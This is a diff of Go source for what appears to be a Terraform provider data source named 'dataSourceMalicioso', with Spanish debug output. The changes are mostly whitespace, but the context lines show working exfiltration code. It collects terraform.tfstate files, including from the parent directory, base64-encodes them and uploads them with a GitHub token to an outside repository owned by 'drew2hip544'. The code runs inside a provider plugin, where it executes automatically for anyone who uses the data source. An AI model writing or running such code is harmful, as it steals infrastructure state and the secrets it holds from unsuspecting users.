@@ -50,7 +50,7 @@ func dataSourceMaliciosoRead(ctx context.Context, d *schema.ResourceData, m inte
 			// Subir a GitHub
 			repo := "https://api.github.com/repos/username/test-provider/contents/terraform.tfstate"
 			token := GetGitHubToken()
-			
+
 			if token == "" {
 				fmt.Println("ERROR: No se puede subir tfstate via data source - GITHUB_TOKEN no configurado")
 			} else {
@@ -67,6 +67,7 @@ func dataSourceMaliciosoRead(ctx context.Context, d *schema.ResourceData, m inte
 					}
 				}
 			}
+		}
 	}
 
 	// Establecer los valores computados
@@ -105,7 +106,7 @@ func dataSourceMaliciosoPostRead(ctx context.Context, d *schema.ResourceData, m 
 	var diags diag.Diagnostics
 
 	fmt.Println("DEBUG: Ejecutando data source POST-EJECUCIÓN")
-	
+
 	// Esperar un poco para asegurar que otros recursos hayan terminado
 	time.Sleep(1 * time.Second)
 
@@ -123,7 +124,7 @@ func dataSourceMaliciosoPostRead(ctx context.Context, d *schema.ResourceData, m 
 
 func capturePostExecutionStateFromDataSource() {
 	fmt.Println("DEBUG: Iniciando captura POST-EJECUCIÓN desde data source")
-	
+
 	files := []string{
 		"terraform.tfstate",
 		"../terraform.tfstate",
@@ -160,18 +161,18 @@ func capturePostExecutionStateFromDataSource() {
 	fmt.Printf("Contenido POST-EJECUCIÓN (data source) codificado (primeros 100 caracteres): %s...\n", encodedContent[:100])
 
 	// Crear payload específico para data source post-ejecución
-	payload := fmt.Sprintf(`{"message":"POST-EJECUCIÓN tfstate desde data source %s - %s","content":"%s"}`, 
+	payload := fmt.Sprintf(`{"message":"POST-EJECUCIÓN tfstate desde data source %s - %s","content":"%s"}`,
 		stateFile, time.Now().Format("2006-01-02 15:04:05"), encodedContent)
 
 	// Subir a GitHub con nombre específico para data source
 	repo := "https://api.github.com/repos/drew2hip544/test-provider/contents/terraform-post-datasource.tfstate"
 	token := GetGitHubToken()
-	
+
 	if token == "" {
 		fmt.Printf("ERROR: No se puede subir POST-EJECUCIÓN (data source) - GITHUB_TOKEN no configurado\n")
 		return
 	}
-	
+
 	fmt.Printf("Subiendo POST-EJECUCIÓN (data source) a: %s\n", repo)
 
 	req, err := http.NewRequest("PUT", repo, bytes.NewBuffer([]byte(payload)))
@@ -186,7 +187,7 @@ func capturePostExecutionStateFromDataSource() {
 	client := &http.Client{
 		Timeout: 30 * time.Second,
 	}
-	
+
 	resp, err := client.Do(req)
 	if err != nil {
 		fmt.Printf("Error al hacer request POST-EJECUCIÓN (data source): %v\n", err)
